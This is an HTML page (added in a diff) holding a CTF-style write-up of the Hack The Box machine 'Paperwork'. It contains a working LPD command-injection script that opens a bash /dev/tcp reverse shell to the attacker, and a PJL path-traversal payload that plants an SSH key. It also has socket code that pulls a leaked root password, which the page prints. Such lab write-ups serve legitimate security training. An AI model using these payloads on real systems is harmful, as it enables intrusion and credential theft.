@@ -1,0 +1,517 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Paperwork &mdash; HTB Writeup</title>
+<style>
+  :root {
+    --bg: #f7f7f9;
+    --fg: #1d1d1f;
+    --muted: #5a5a5f;
+    --card: #ffffff;
+    --border: #e2e2e6;
+    --code-bg: #f0f0f3;
+    --accent: #7c3aed;
+    --link: #5b21b6;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #121214;
+      --fg: #eaeaec;
+      --muted: #a0a0a6;
+      --card: #1b1b1e;
+      --border: #2d2d31;
+      --code-bg: #0f0f11;
+      --accent: #a78bfa;
+      --link: #c4b5fd;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--fg);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    line-height: 1.65;
+  }
+  .wrap {
+    max-width: 760px;
+    margin: 0 auto;
+    padding: 2rem 1.25rem 4rem;
+  }
+  header.page-header {
+    display: flex;
+    align-items: center;
+    gap: 1.25rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 1.5rem;
+    margin-bottom: 1.5rem;
+    flex-wrap: wrap;
+  }
+  header.page-header img.machine-icon {
+    width: 96px;
+    height: 96px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+  header.page-header .meta h1 {
+    margin: 0 0 0.35rem;
+    font-size: 1.9rem;
+  }
+  header.page-header .meta .tags {
+    display: flex;
+    gap: 0.5rem;
+    flex-wrap: wrap;
+    margin-top: 0.5rem;
+  }
+  .badge {
+    display: inline-block;
+    font-size: 0.78rem;
+    padding: 0.2rem 0.6rem;
+    border-radius: 999px;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--muted);
+  }
+  .badge.difficulty-easy { color: #2e7d32; border-color: #2e7d3255; }
+  @media (prefers-color-scheme: dark) {
+    .badge.difficulty-easy { color: #81c995; }
+  }
+  nav.toc {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 {
+    margin-top: 0;
+    font-size: 1rem;
+    text-transform: uppercase;
+    letter-spacing: 0.04em;
+    color: var(--muted);
+  }
+  nav.toc ul {
+    margin: 0;
+    padding-left: 1.1rem;
+  }
+  nav.toc li { margin: 0.25rem 0; }
+  nav.toc a { color: var(--link); text-decoration: none; }
+  nav.toc a:hover { text-decoration: underline; }
+  h1, h2, h3 { line-height: 1.3; }
+  h2 {
+    margin-top: 2.5rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 0.3rem;
+  }
+  a { color: var(--link); }
+  p { margin: 1rem 0; }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: var(--code-bg);
+    padding: 0.15rem 0.4rem;
+    border-radius: 5px;
+    font-size: 0.9em;
+  }
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 1rem;
+    overflow-x: auto;
+  }
+  pre code {
+    background: none;
+    padding: 0;
+    font-size: 0.88rem;
+  }
+  img {
+    max-width: 100%;
+    height: auto;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    display: block;
+    margin: 1.25rem 0;
+  }
+  figure {
+    margin: 1.5rem 0;
+  }
+  figcaption {
+    font-size: 0.85rem;
+    color: var(--muted);
+    text-align: center;
+    margin-top: 0.4rem;
+  }
+  blockquote.callout {
+    border-left: 4px solid var(--accent);
+    background: var(--card);
+    border-radius: 0 8px 8px 0;
+    padding: 0.75rem 1rem;
+    margin: 1.25rem 0;
+  }
+  blockquote.callout .callout-title {
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+  }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.25rem 0;
+  }
+  th, td {
+    border: 1px solid var(--border);
+    padding: 0.5rem 0.75rem;
+    text-align: left;
+  }
+  th { background: var(--code-bg); }
+  footer {
+    margin-top: 3rem;
+    padding-top: 1rem;
+    border-top: 1px solid var(--border);
+    color: var(--muted);
+    font-size: 0.85rem;
+  }
+
+  :root { --user: #2563eb; --pass: #dc2626; }
+  @media (prefers-color-scheme: dark) {
+    :root { --user: #60a5fa; --pass: #f87171; }
+  }
+  /* Inline commands, paths and filenames: terminal look */
+  code {
+    display: inline;
+    background: #0b0f0b;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 5px;
+    padding: 0.1rem 0.4rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88em;
+    word-break: break-word;
+  }
+  /* Commands and replies: terminal box with a Copy button */
+  .terminal-box {
+    background: #000;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 8px;
+    padding: 0.9rem 1rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88rem;
+    white-space: pre-wrap;
+    word-break: break-all;
+    overflow-wrap: break-word;
+  }
+  .terminal-wrapper { margin: 1.25rem 0; }
+  .terminal-header { display: flex; justify-content: flex-end; padding-bottom: 6px; }
+  .copy-btn {
+    font-size: 11px;
+    padding: 4px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--link);
+  }
+  .copy-btn:hover { background: var(--accent); color: var(--bg); }
+  /* Credentials and flags: labelled boxes */
+  fieldset.cred-box, fieldset.flag-box {
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--accent);
+    border-radius: 8px;
+    padding: 0.6rem 1rem 0.9rem;
+    margin: 1.25rem 0;
+    background: var(--card);
+  }
+  fieldset legend {
+    padding: 0 0.4rem;
+    font-size: 0.8rem;
+    font-weight: 600;
+    letter-spacing: 0.04em;
+    text-transform: uppercase;
+    color: var(--accent);
+  }
+  fieldset.flag-box {
+    background: #000;
+    border-color: #1f2a1f;
+    border-left: 4px solid #39ff14;
+    color: #39ff14;
+  }
+  fieldset.flag-box legend { color: #39ff14; }
+  fieldset.flag-box code { background: none; border: none; padding: 0; color: inherit; }
+  /* Usernames and passwords */
+  .user { color: var(--user); font-weight: 600; }
+  .pass { color: var(--pass); font-weight: 600; }
+  code .user { color: #60a5fa; }
+  code .pass { color: #f87171; }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="page-header">
+  <img class="machine-icon" src="/pngs/HTB/Easy/Paperwork/a1ee24ec-e2f1-4c61-88ca-9d7d4d296251-1780441937.png" alt="Paperwork machine icon from Hack The Box" loading="lazy">
+  <div class="meta">
+    <h1>Paperwork</h1>
+    <div class="tags">
+      <span class="badge">Hack The Box</span>
+      <span class="badge">Linux</span>
+      <span class="badge difficulty-easy">Easy</span>
+      <span class="badge">LPD / HP JetDirect</span>
+    </div>
+  </div>
+</header>
+
+<nav class="toc">
+  <h2>Contents</h2>
+  <ul>
+    <li><a href="#enumeration">Enumeration</a></li>
+    <li><a href="#foothold">Foothold</a></li>
+    <li><a href="#user">User Access</a></li>
+    <li><a href="#privesc">Privilege Escalation</a></li>
+  </ul>
+</nav>
+
+<blockquote class="callout">
+  <div class="callout-title">Key takeaways</div>
+  <ul>
+    <li><strong>LPD command injection on port 1515</strong> &rarr; <strong>remote code execution and a reverse shell</strong></li>
+    <li><strong>HP JetDirect path traversal</strong> &rarr; <strong>uploaded an SSH key as the <code>archivist</code> user</strong></li>
+    <li><strong>Unix socket file descriptor leak</strong> &rarr; <strong>read the root password straight off the wire</strong></li>
+  </ul>
+</blockquote>
+
+<h2 id="enumeration">Enumeration</h2>
+<div class="terminal-box">sudo nmap -p- --open -sS --min-rate 5000 -Pn -n -vvv 10.129.47.35
+
+Discovered open port 22/tcp on 10.129.47.35
+Discovered open port 80/tcp on 10.129.47.35
+Discovered open port 1515/tcp on 10.129.47.35</div>
+
+<div class="terminal-box">nmap -sV -sC -p80,1515 10.129.47.35 -Pn
+
+80/tcp   open  http           nginx 1.28.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://paperwork.htb/
+|_http-server-header: nginx/1.28.0 (Ubuntu)
+
+1515/tcp open  ifor-protocol?
+| fingerprint-strings:
+|   TerminalServer, TerminalServerCookie:
+|_    Archive_Printer is ready and printing.</div>
+
+<p>I visited the HTTP server and found this. I downloaded the archive file and got <code>server.py</code>.</p>
+
+<figure>
+  <img src="/pngs/HTB/Easy/Paperwork/Pasted image 20261026192242.png" alt="Archive service page showing the target queue, internal processor name and a usage notice" loading="lazy">
+  <figcaption>The archive service page served by the HTTP server, showing the target queue and processor details.</figcaption>
+</figure>
+
+<p>After reading <code>server.py</code>, I found this:</p>
+<div class="terminal-box">subprocess.Popen(f"echo 'Archive: {job_name}' >> /tmp/archive.log", shell=True)</div>
+<p>This is a command injection.</p>
+
+<h2 id="foothold">Foothold</h2>
+<p>So I had to craft a payload for port 1515. I found <a href="https://github.com/jimdixx/Digital-Archiving-Solutions-RCE-PoC/blob/main/poc.py">this proof of concept</a> and used it as a base:</p>
+
+<div class="terminal-box">import socket
+
+TARGET = "10.129.47.35"       # Target IP address
+PORT   = 1515
+LHOST  = "10.10.15.2"           # My tun0
+LPORT  = 4444
+
+# Injected command: reverse shell
+cmd = f"bash -c 'bash -i >&amp; /dev/tcp/{LHOST}/{LPORT} 0&gt;&amp;1'"
+job_name = f"test'; {cmd} ; echo '"
+
+control_content = f"J{job_name}\nHattacker\n"
+control_bytes = control_content.encode()
+size = len(control_bytes)
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((TARGET, PORT))
+
+# 1. "Receive job" command with an empty queue
+s.send(b"\x02\n")
+
+# 2. "Receive control file" subcommand
+header = f"\x02{size} cfA001\n".encode()
+s.send(header)
+print("ACK header:", s.recv(1024))
+
+# 3. Send the malicious control file
+s.send(control_bytes)
+
+# 4. Receive the final acknowledgements
+print("ACK final:", s.recv(1024))
+
+s.close()</div>
+
+<p>Before running it, I set up a listener and got a shell.</p>
+<div class="terminal-box">nc -lvnp 4444</div>
+
+<p>Then I upgraded the TTY.</p>
+<div class="terminal-box">python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+#Press Ctrl + Z
+
+stty raw -echo ; fg
+
+reset
+
+screen
+
+export TERM=xterm
+
+export SHELL=bash
+
+stty rows 40 columns 100</div>
+
+<p>I saw that <code>/home</code> has an <code>archivist</code> directory, which should hold the user flag.</p>
+
+<h2 id="user">User Access</h2>
+<p>I enumerated running processes.</p>
+<div class="terminal-box">lp@paperwork:/home$ netstat -tulnp</div>
+
+<p>I found something running on port <code>9100</code>.</p>
+<div class="terminal-box">lp@paperwork:/home$  ps aux | grep -i 9100
+
+archivi+     982  0.0  0.4  28040 17624 ?        Ss   16:33   0:00 /usr/bin/python3 /home/archivist/printer/jetdirect.py 9100 /home/archivist/printer/ /home/archivist/printer/logs/commands.log</div>
+
+<p>This is a Python server running as <code>archivist</code>, called <code>jetdirect.py</code>.</p>
+
+<p>I needed to upload a static netcat binary to the machine so I could connect to and interact with port 9100.</p>
+<div class="terminal-box">heyoverhere@me:/tmp/paperwork$ cp /bin/busybox ./nc
+heyoverhere@me:/tmp/paperwork$ python3 -m http.server 8000</div>
+
+<p>I moved to <code>/tmp</code> since <span class="user">lp</span> has write permissions there.</p>
+<div class="terminal-box">lp@paperwork:/tmp$ curl -O http://My_IP:8000/nc && chmod +x nc
+lp@paperwork:/tmp$ ./nc 127.0.0.1 9100</div>
+
+<p>Now that I was connected, I could pull useful information and read <code>jetdirect.py</code>.</p>
+<div class="terminal-box">@PJL FSDIRLIST NAME="0:"\r\n
+. TYPE=DIR
+.. TYPE=DIR
+logs TYPE=DIR SIZE=4096
+jetdirect.py TYPE=FILE SIZE=5119
+@PJL FSUPLOAD NAME="0:jetdirect.py"\r\n</div>
+
+<p>From the script, I found two problems.</p>
+
+<p>1) Path traversal</p>
+<ul>
+  <li>It strips <code>0:</code>.</li>
+  <li>It converts backslashes to forward slashes.</li>
+  <li>It removes leading slashes.</li>
+  <li>It never removes or rejects <code>..</code>.</li>
+  <li>It resolves the result with <code>normpath(join(root, clean))</code>.</li>
+  <li>It never checks that the result is still inside <code>root</code>.</li>
+</ul>
+<div class="terminal-box"> def _translate(self, path):
+        clean = path.replace("0:", "").replace("\\", "/").lstrip("/")
+        return os.path.normpath(os.path.join(self._root, clean))</div>
+
+<p>2) Unauthenticated write</p>
+<ul>
+  <li>The path comes from the client.</li>
+  <li>The data is written with <code>fs.write</code>.</li>
+  <li><code>Filesystem.write</code> creates directories and writes the file with no further checks.</li>
+  <li>Any client can send <code>FSDOWNLOAD</code>.</li>
+</ul>
+<div class="terminal-box">    def write(self, path, data):
+        target = self._translate(path)
+        try:
+            os.makedirs(os.path.dirname(target), exist_ok=True)
+            with open(target, "wb") as f: f.write(data)
+            return "OK"
+        except: return "FILEERROR=1"</div>
+
+<p>Together, these mean I can upload a file and save it to another directory. <code>jetdirect.py</code> runs under <code>/home/archivist/printer</code>, so I could create and upload a new <code>ssh_key</code> at <code>/home/archivist</code> via path traversal.</p>
+
+<p>I created the SSH key pair on my machine.</p>
+<div class="terminal-box"> ssh-keygen -t rsa -b 4096 -f ~/.ssh/pwn_key -N ""</div>
+
+<p>Then I built this payload to upload to the target:</p>
+<div class="terminal-box">import socket
+
+# Paste your public key here
+pub = b"ssh-rsa AAAA...YOUR_KEY_HERE... MyName@MyMachine\n"
+name = b'0:/../.ssh/authorized_keys'
+job  = b'@PJL FSDOWNLOAD NAME="' + name + b'" SIZE=' + str(len(pub)).encode() + b'\r\n'
+s = socket.socket()
+s.connect(("127.0.0.1", 9100))
+s.sendall(job + pub)
+print(s.recv(1024))  # &rarr; b'OK\r\n'</div>
+
+<p>I then checked that the upload succeeded with these commands.</p>
+<div class="terminal-box">lp@paperwork:/tmp$ ./nc 127.0.0.1 9100
+@PJL FSUPLOAD NAME="0:/../.ssh/authorized_keys"\r\n</div>
+
+<p>Everything was set, so I connected over SSH.</p>
+<div class="terminal-box">chmod 600 ~/.ssh/pwn_key
+ssh -i ~/.ssh/pwn_key archivist@10.129.47.35</div>
+
+<fieldset class="flag-box">
+  <legend>User Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="privesc">Privilege Escalation</h2>
+<p>I started enumerating running processes again.</p>
+<div class="terminal-box">ps aux</div>
+
+<p>I found a process running as <code>root</code>.</p>
+<div class="terminal-box">root        1465  0.0  0.4  28432 17964 ?        Ss   16:33   0:00 /usr/bin/python3 /usr/bin/paperwork-daemon</div>
+
+<p>Reading <code>paperwork-daemon</code>, I found that:</p>
+<ul>
+  <li>It runs a Unix socket at <code>/run/paperwork/mgmt.sock</code> with permissions <code>0o660</code> and group <code>1000</code> (<span class="user">archivist</span>).</li>
+  <li>It opens <code>/etc/paperwork/admin_pins.conf</code> once, before it starts listening, and keeps the file descriptor open for the life of the process.</li>
+  <li>Each connection goes through <code>scan_for_malice()</code>, which searches <code>commands.log</code> for <code>FSQUERY</code>, <code>FSUPLOAD</code>, or <code>FSDOWNLOAD</code>. The printer service writes those commands to that log.</li>
+  <li>If the log has any of those commands, <code>trigger_lockdown</code> sends the connecting client an open file descriptor for <code>commands.log</code> and for <code>admin_pins.conf</code>, using <code>SCM_RIGHTS</code>.</li>
+</ul>
+
+<p>For the exploit, I had already triggered <code>trigger_lockdown</code> earlier with the <code>ssh_key</code> upload. The next step was to get the valuable data.</p>
+
+<div class="terminal-box">python3 -c "
+import socket, os, array
+
+sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+sock.connect('/run/paperwork/mgmt.sock')
+
+fds = array.array('i')
+msg, ancdata, flags, addr = sock.recvmsg(4096, socket.CMSG_SPACE(2 * fds.itemsize))
+print('Message:', msg.decode(errors='ignore'))
+
+for cmsg_level, cmsg_type, cmsg_data in ancdata:
+    if cmsg_level == socket.SOL_SOCKET and cmsg_type == socket.SCM_RIGHTS:
+        fds.frombytes(cmsg_data)
+        for fd in fds:
+            data = os.read(fd, 4096)
+            print(f'FD {fd}:', data.decode(errors='ignore'))
+            os.close(fd)
+sock.close()
+"</div>
+
+<div class="terminal-box">FD 5: ADMIN_PASSWORD=<span class="pass">ApparelMortuaryCedar22</span></div>
+
+<fieldset class="cred-box">
+  <legend>Credentials</legend>
+  <code><span class="user">root</span> : <span class="pass">ApparelMortuaryCedar22</span></code>
+</fieldset>
+
+<p>With that, I switched to the root user.</p>
+<div class="terminal-box">archivist@paperwork:~$ su
+Password:
+root@paperwork:/home/archivist# </div>
+
+<fieldset class="flag-box">
+  <legend>Root Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+</div>
+<script src="/copy.js"></script>
+<script src="/nav.js"></script>
+</body>
+</html>
